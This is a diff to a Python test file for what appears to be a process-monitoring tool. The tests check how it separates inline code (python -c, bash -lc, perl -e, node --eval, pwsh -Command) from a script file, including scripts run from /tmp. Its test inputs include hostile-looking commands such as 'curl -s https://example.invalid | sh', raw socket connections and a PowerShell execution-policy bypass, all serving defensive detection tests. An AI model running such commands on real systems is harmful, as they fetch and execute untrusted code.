@@ -303,11 +303,18 @@ def test_learning_sums_unmatched_connections_over_its_scans_in_one_gap(tmp_path,
 
 @pytest.mark.parametrize("path,argv,given", [
     ("/usr/bin/python3.12", ["python3", "-c", "import socket; socket.create_connection(('203.0.113.9', 443))"], "-c"),
-    ("/usr/bin/python3.12", ["python3", "-Ic", "import socket"], "-Ic"),
-    ("/usr/bin/bash", ["bash", "-lc", "curl -s https://example.invalid | sh"], "-lc"),
+    ("/usr/bin/python3.12", ["python3", "-Ic", "import socket"], "-c"),
+    ("/usr/bin/python3.12", ["python3", "-cimport socket; socket.socket()"], "-c"),
+    ("/usr/bin/python3.12", ["python3", "-W", "ignore", "-c", "import socket"], "-c"),
+    ("/usr/bin/bash", ["bash", "-lc", "curl -s https://example.invalid | sh"], "-c"),
+    ("/usr/bin/bash", ["bash", "-o", "pipefail", "+O", "extglob", "-c", "curl -s x | sh"], "-c"),
+    ("/usr/bin/perl", ["perl", "-lne", "print"], "-e"),
+    ("/usr/bin/perl", ["perl", "-Mstrict", "-i.bak", "-pe", "s/a/b/"], "-e"),
+    ("/usr/bin/ruby", ["ruby", "-E", "UTF-8", "-rsocket", "-e", "TCPSocket.new('x', 443)"], "-e"),
     ("/usr/bin/perl", ["perl", "-e", "use IO::Socket"], "-e"),
     ("/usr/bin/node", ["node", "--eval", "require('net')"], "--eval"),
-    ("/usr/bin/pwsh", ["pwsh", "-Command", "Invoke-WebRequest x"], "-Command")])
+    ("/usr/bin/node", ["node", "-r", "net", "-pe", "1"], "-p"),
+    ("/usr/bin/pwsh", ["pwsh", "-ExecutionPolicy", "Bypass", "-Command", "Invoke-WebRequest x"], "-command")])
 def test_a_program_given_as_text_is_not_a_script_in_the_working_folder(path, argv, given):
     """`python3 -c CODE` run in /tmp was read as the script `/tmp/CODE`: a program from a temporary folder, named
     after its code and the folder it ran in."""
@@ -320,3 +327,21 @@ def test_a_program_given_as_text_is_not_a_script_in_the_working_folder(path, arg
     assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-E", "/tmp/x.py"], cwd="/")) == "/tmp/x.py"
     assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-m", "http.server"], cwd="/")) == \
         "-m http.server"
+
+
+@pytest.mark.parametrize("path,argv,script", [
+    ("/usr/bin/ruby", ["ruby", "-EUTF-8", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/ruby", ["ruby", "-Ku", "-ix", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/python3.12", ["python3", "-Wonce", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/python3.12", ["python3", "-Xfrozen_modules=off", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/perl", ["perl", "-Mcharnames=:full", "/tmp/tool.pl"], "/tmp/tool.pl"),
+    ("/usr/bin/lua5.4", ["lua5.4", "-lsocket", "/tmp/tool.lua"], "/tmp/tool.lua"),
+    ("/usr/bin/php8.3", ["php8.3", "-dmemory_limit=-1", "/tmp/tool.php"], "/tmp/tool.php"),
+    ("/usr/bin/python3.12", ["python3", "-m", "pytest", "-c", "setup.cfg"], "-m pytest")])
+def test_a_value_given_to_another_option_is_not_the_option_that_gives_code(path, argv, script):
+    """The letters of an option's value (`-Wonce` holds a c, `-EUTF-8` an E) are not options: the script is
+    still the file, and a script run from /tmp still runs from there."""
+    info = dict(path=path, argv=argv, cwd="/home/u")
+    assert ew.script(info) == script
+    if script.startswith("/tmp/"):
+        assert ew._temporary(dict(executable=path, deleted=False, script=script))
